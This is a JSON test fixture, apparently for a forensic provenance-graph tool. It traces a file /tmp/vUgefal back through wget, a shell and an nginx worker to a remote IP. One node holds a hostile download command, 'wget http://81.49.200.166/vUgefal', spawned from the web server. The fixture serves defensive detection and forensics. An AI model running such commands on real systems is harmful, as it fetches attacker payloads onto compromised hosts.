@@ -1,0 +1,150 @@
+{
+  "edges": [
+    {
+      "dst": 1,
+      "id": 0,
+      "kind": "Recv",
+      "source_offset": 18402119,
+      "src": 0,
+      "ts": "1970-01-01T00:00:00.000001000Z"
+    },
+    {
+      "dst": 2,
+      "id": 1,
+      "kind": "Spawn",
+      "source_offset": 18419006,
+      "src": 1,
+      "ts": "1970-01-01T00:00:00.000002000Z"
+    },
+    {
+      "dst": 3,
+      "id": 2,
+      "kind": "Spawn",
+      "source_offset": 18419112,
+      "src": 2,
+      "ts": "1970-01-01T00:00:00.000003000Z"
+    },
+    {
+      "dst": 4,
+      "id": 3,
+      "kind": "Write",
+      "source_offset": 18429372,
+      "src": 3,
+      "ts": "1970-01-01T00:00:00.000004000Z"
+    }
+  ],
+  "graph": {
+    "edge_count": 4,
+    "format_version": 1,
+    "node_count": 5,
+    "source": "fixture"
+  },
+  "nodes": [
+    {
+      "cmdline": null,
+      "entity": "00000000000000000000000000000001",
+      "exe_path": null,
+      "first_ts": "1970-01-01T00:00:00.000001000Z",
+      "id": 0,
+      "kind": "NetworkEndpoint",
+      "last_ts": "1970-01-01T00:00:00.000001000Z",
+      "local_addr": null,
+      "local_port": null,
+      "path": null,
+      "pid": null,
+      "ppid": null,
+      "remote_addr": "81.49.200.166",
+      "remote_port": 80,
+      "uid": null,
+      "username": null
+    },
+    {
+      "cmdline": "nginx: worker process",
+      "entity": "00000000000000000000000000000002",
+      "exe_path": "/usr/local/sbin/nginx",
+      "first_ts": "1970-01-01T00:00:00.000001000Z",
+      "id": 1,
+      "kind": "Process",
+      "last_ts": "1970-01-01T00:00:00.000002000Z",
+      "local_addr": null,
+      "local_port": null,
+      "path": null,
+      "pid": 4721,
+      "ppid": null,
+      "remote_addr": null,
+      "remote_port": null,
+      "uid": null,
+      "username": null
+    },
+    {
+      "cmdline": "/bin/sh -c wget http://81.49.200.166/vUgefal",
+      "entity": "00000000000000000000000000000003",
+      "exe_path": "/bin/sh",
+      "first_ts": "1970-01-01T00:00:00.000002000Z",
+      "id": 2,
+      "kind": "Process",
+      "last_ts": "1970-01-01T00:00:00.000003000Z",
+      "local_addr": null,
+      "local_port": null,
+      "path": null,
+      "pid": 4988,
+      "ppid": null,
+      "remote_addr": null,
+      "remote_port": null,
+      "uid": null,
+      "username": null
+    },
+    {
+      "cmdline": "wget http://81.49.200.166/vUgefal",
+      "entity": "00000000000000000000000000000004",
+      "exe_path": "/usr/bin/wget",
+      "first_ts": "1970-01-01T00:00:00.000003000Z",
+      "id": 3,
+      "kind": "Process",
+      "last_ts": "1970-01-01T00:00:00.000004000Z",
+      "local_addr": null,
+      "local_port": null,
+      "path": null,
+      "pid": 4991,
+      "ppid": null,
+      "remote_addr": null,
+      "remote_port": null,
+      "uid": null,
+      "username": null
+    },
+    {
+      "cmdline": null,
+      "entity": "00000000000000000000000000000005",
+      "exe_path": null,
+      "first_ts": "1970-01-01T00:00:00.000004000Z",
+      "id": 4,
+      "kind": "File",
+      "last_ts": "1970-01-01T00:00:00.000004000Z",
+      "local_addr": null,
+      "local_port": null,
+      "path": "/tmp/vUgefal",
+      "pid": null,
+      "ppid": null,
+      "remote_addr": null,
+      "remote_port": null,
+      "uid": null,
+      "username": null
+    }
+  ],
+  "query": {
+    "at": "1970-01-01T00:00:00.000004000Z",
+    "kind": "why",
+    "selector": "/tmp/vUgefal",
+    "target": 4
+  },
+  "result": {
+    "complete": true,
+    "truncation_reason": null
+  },
+  "roots": [
+    0
+  ],
+  "schema_version": 1,
+  "truncated_at": []
+}
+
